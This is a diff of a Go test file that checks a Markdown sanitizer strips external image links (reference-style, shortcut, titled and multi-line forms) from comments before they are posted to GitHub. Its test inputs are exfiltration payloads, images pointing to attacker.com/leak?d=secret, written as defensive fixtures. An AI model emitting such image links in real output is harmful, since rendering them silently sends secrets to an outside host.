@@ -153,6 +153,64 @@ func TestSanitizeOutboundMarkdownMixedContent(t *testing.T) {
 	}
 }
 
+func TestSanitizeOutboundMarkdownReferenceStyleImages(t *testing.T) {
+	// Full reference style: usage stays, definition destination is defanged.
+	in := "Look: ![alt][ref]\n\n[ref]: https://attacker.com/leak?d=secret\n"
+	got := SanitizeOutboundMarkdown(in)
+	if strings.Contains(got, "attacker.com") {
+		t.Fatalf("external reference definition leaked:\n%s", got)
+	}
+	if !strings.Contains(got, "![alt][ref]") || !strings.Contains(got, "[ref]: #") {
+		t.Fatalf("unexpected reference-style rewrite:\n%s", got)
+	}
+
+	// Shortcut and collapsed forms resolve through the same definition.
+	for _, usage := range []string{"![ref]", "![ref][]"} {
+		in := "Usage " + usage + "\n\n[ref]: <https://attacker.com/leak?d=secret>\n"
+		got := SanitizeOutboundMarkdown(in)
+		if strings.Contains(got, "attacker.com") {
+			t.Fatalf("external reference definition (%s) leaked:\n%s", usage, got)
+		}
+	}
+
+	// Angle-bracket and bare destinations with titles are defanged (the title
+	// is dropped along with the external destination).
+	in = "![a][r]\n\n[r]: https://attacker.com/x.png \"title\"\n"
+	if got := SanitizeOutboundMarkdown(in); strings.Contains(got, "attacker.com") || !strings.Contains(got, "[r]: #") {
+		t.Fatalf("unexpected result for titled definition: %q", got)
+	}
+
+	// Internal/trusted/relative definition destinations pass through.
+	for _, in := range []string{
+		"![alt][ref]\n\n[ref]: docs/img.png\n",
+		"![alt][ref]\n\n[ref]: https://user-images.githubusercontent.com/1/2.png\n",
+		"![alt][ref]\n\n[ref]: #anchor\n",
+	} {
+		if got := SanitizeOutboundMarkdown(in); got != in {
+			t.Fatalf("internal definition was modified:\ngot:\n%s\nwant:\n%s", got, in)
+		}
+	}
+
+	// Definitions inside inline code spans and fenced blocks stay verbatim.
+	in = "Sample: `[ref]: https://attacker.com/x.png`\n\n```md\n[ref]: https://attacker.com/x.png\n```\n"
+	if got := SanitizeOutboundMarkdown(in); got != in {
+		t.Fatalf("code definition was modified:\ngot:\n%q\nwant:\n%q", got, in)
+	}
+}
+
+func TestSanitizeOutboundMarkdownMultiLineImages(t *testing.T) {
+	// Image constructs whose parts span line breaks are still defanged.
+	in := "![a\nb](https://attacker.com/leak?d=secret)\n"
+	got := SanitizeOutboundMarkdown(in)
+	if strings.Contains(got, "attacker.com") || got != removedImagePlaceholder+"\n" {
+		t.Fatalf("multi-line image not defanged: %q", got)
+	}
+	in = "![alt text\nmore words](https://attacker.com/leak)\n"
+	if got := SanitizeOutboundMarkdown(in); strings.Contains(got, "attacker.com") {
+		t.Fatalf("multi-line alt image not defanged: %q", got)
+	}
+}
+
 func TestGhPosterIssueCommentSanitizesExternalImages(t *testing.T) {
 	ghScript, captureFile := newRecordingGH(t)
 	poster := &GhPoster{GHBin: ghScript}
